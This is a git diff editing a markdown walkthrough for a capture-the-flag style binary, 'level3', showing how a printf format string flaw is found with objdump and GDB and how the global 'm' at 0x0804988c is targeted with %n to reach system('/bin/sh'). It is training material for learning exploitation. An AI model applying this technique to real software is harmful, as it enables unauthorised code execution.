@@ -1,6 +1,6 @@
 # Intro
 
-This guide describes the process used to exploit a format string vulnerability in the `level3` executable. The vulnerability allows arbitrary memory modification using the `%n` format specifier in `printf`, ultimately leading to execution of `system("/bin/sh")`.
+This guide describes the process used to exploit a **format string vulnerability** in the `level3` executable. The vulnerability allows arbitrary memory modification using the `%n` format specifier in `printf`, ultimately leading to execution of `system("/bin/sh")`.
 
 # Exploit
 
@@ -44,6 +44,10 @@ This allows format specifiers such as:
 
 ## Step 0 – Inspect Program Behavior
 
+The first task is to understand how user input is handled.
+
+Relevant code:
+
 ```bash
 objdump -s -j .rodata ./level3
 ```
@@ -55,49 +59,40 @@ Contents of section .rodata:
  80485f8 03000000 01000200 57616974 20776861  ........Wait wha
  8048608 743f210a 002f6269 6e2f7368 00        t?!../bin/sh.  
 ```
+and
 
 ```bash
 objdump -d ./level3
 ```
 
-Output
+Output (shortened):
 
 ```asm
 080484a4 <v>:
- 80484a4:	55                   	push   %ebp
- 80484a5:	89 e5                	mov    %esp,%ebp
- 80484a7:	81 ec 18 02 00 00    	sub    $0x218,%esp
- 80484ad:	a1 60 98 04 08       	mov    0x8049860,%eax
- 80484b2:	89 44 24 08          	mov    %eax,0x8(%esp)
- 80484b6:	c7 44 24 04 00 02 00 	movl   $0x200,0x4(%esp)
- 80484bd:	00 
- 80484be:	8d 85 f8 fd ff ff    	lea    -0x208(%ebp),%eax
- 80484c4:	89 04 24             	mov    %eax,(%esp)
- 80484c7:	e8 d4 fe ff ff       	call   80483a0 <fgets@plt>
- 80484cc:	8d 85 f8 fd ff ff    	lea    -0x208(%ebp),%eax
- 80484d2:	89 04 24             	mov    %eax,(%esp)
- 80484d5:	e8 b6 fe ff ff       	call   8048390 <printf@plt>
- 80484da:	a1 8c 98 04 08       	mov    0x804988c,%eax
- 80484df:	83 f8 40             	cmp    $0x40,%eax
- 80484e2:	75 34                	jne    8048518 <v+0x74>
- 80484e4:	a1 80 98 04 08       	mov    0x8049880,%eax
- 80484e9:	89 c2                	mov    %eax,%edx
- 80484eb:	b8 00 86 04 08       	mov    $0x8048600,%eax
- 80484f0:	89 54 24 0c          	mov    %edx,0xc(%esp)
- 80484f4:	c7 44 24 08 0c 00 00 	movl   $0xc,0x8(%esp)
- 80484fb:	00 
- 80484fc:	c7 44 24 04 01 00 00 	movl   $0x1,0x4(%esp)
- 8048503:	00 
- 8048504:	89 04 24             	mov    %eax,(%esp)
- 8048507:	e8 a4 fe ff ff       	call   80483b0 <fwrite@plt>
- 804850c:	c7 04 24 0d 86 04 08 	movl   $0x804860d,(%esp)
- 8048513:	e8 a8 fe ff ff       	call   80483c0 <system@plt>
- 8048518:	c9                   	leave  
- 8048519:	c3                   	ret 
+80484be: lea -0x208(%ebp),%eax
+80484c7: call fgets@plt
+
+80484d2: mov %eax,(%esp)
+80484d5: call printf@plt
 ```
 
 The programm takes the user input using `fgets()`, then passes it directly into `printf()` argument. So instead of using it as `printf("%s", buf);` it uses `printf(buf);` which gives us the possibility of reading and writing to stack and memory.
 
+The program:
+
+Reads user input with fgets().
+Stores it in a local buffer.
+Passes the buffer directly to printf().
+
+This immediately indicates a format string vulnerability.
+
+Further inspection reveals the following condition:
+
+```asm
+80484da: mov 0x804988c,%eax
+80484df: cmp $0x40,%eax
+80484e2: jne 8048518
+```
 
 Disassembly shows (shortend/summarized):
 
@@ -109,7 +104,7 @@ jne leave
 call system("/bin/sh")
 ```
 
-The goal is to set:
+The goal is to modify the value at the following address:
 
 ```text
 0x0804988c = 64 (0x40)
@@ -133,25 +128,45 @@ Observed output:
 AAAA.200.b7fd1ac0.b7ff37d0.41414141
 ```
 
-The value `41414141` (`"AAAA"`) appears at position 4.
+The value `41414141` corresponds to `"AAAA"` and appears at position 4.
 
 This confirms that the correct stack offset is:
 
 ```text
 4
 ```
+This means user-controlled data is treated as argument number four by printf().
 
 ---
 
 ## Step 2 – Identify Target Address
 
-The global variable used for the final comparison is located at:
+The target variable is identified from the disassembly:
 
-```text
-0x0804988c
+```asm
+80484da: mov 0x804988c,%eax
+80484df: cmp $0x40,%eax
 ```
 
-This address will be overwritten using the `%n` specifier.
+Inspection in GDB confirms:
+
+```gdb
+x/wx 0x804988c
+```
+
+Outpur:
+
+```bash
+0x804988c <m>: 0x00000000
+```
+
+Thus:
+
+```text
+Target Variable: m
+Address: 0x0804988c
+Required Value: 64 (0x40)
+```
 
 ---
 
